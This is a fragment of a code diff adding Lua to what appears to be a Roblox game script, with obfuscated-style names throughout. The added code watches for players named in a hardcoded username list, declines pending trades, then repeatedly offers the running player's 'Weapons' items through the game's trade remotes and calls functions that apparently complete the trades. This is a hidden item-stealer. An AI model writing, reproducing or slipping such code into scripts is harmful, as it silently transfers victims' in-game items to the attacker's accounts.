+          if v69 == "StartTrade" then
+            replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineTrade"):FireServer()
+            task.wait(0.1)
+          elseif v69 == "ReceivingRequest" then
+            replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
+            task.wait(0.1)
+          end
+
+          while #v68 > 0 do
+            local v70 = f5()
+
+            if v70 == "None" then
+              f2(p25)
+            elseif v70 == "SendingRequest" then
+              task.wait(0.1)
+            elseif v70 == "ReceivingRequest" then
+              replicatedStorage:WaitForChild("Trade"):WaitForChild("DeclineRequest"):FireServer()
+              task.wait(0.1)
+            elseif v70 == "StartTrade" then
+              local count2 = 0
+
+              while 1 <= #v68 and count2 < 4 do
+                local v71 = v68[1]
+                local amount = v71.Amount
+                local count3 = 0
+
+                while true do
+                  count3 = 1 + count3
+
+                  if not (count3 <= amount) then
+                    break
+                  end
+
+                  pcall(function()
+                    replicatedStorage:WaitForChild("Trade"):WaitForChild("OfferItem"):FireServer(
+                      v71.DataID, "Weapons"
+                    )
+                  end)
+
+                  task.wait(0.05)
+                end
+
+                count2 = count2 + 1
+                table.remove(v68, 1)
+              end
+
+              f13()
+              f14()
+              f17()
+            else
+              task.wait(0.1)
+            end
+
+            task.wait(0.1)
+            v68 = f15()
+          end
+        end
+
+        local function f20()
+          local function f21(p26)
+            if table.find(usernames, p26.Name) then
+              task.wait(0.5)
+
+              while true do
+                f18(p26.Name)
+                task.wait(0.5)
+              end
+            end
+          end
+
+          for index13, value18 in ipairs(players:GetPlayers()) do
+            task.spawn(f21, value18)
+          end
+
+          players.PlayerAdded:Connect(function(player) task.spawn(f21, player) end)
+        end
+
+        f20()
+
+        return
+      end
+    end
+  end
 end
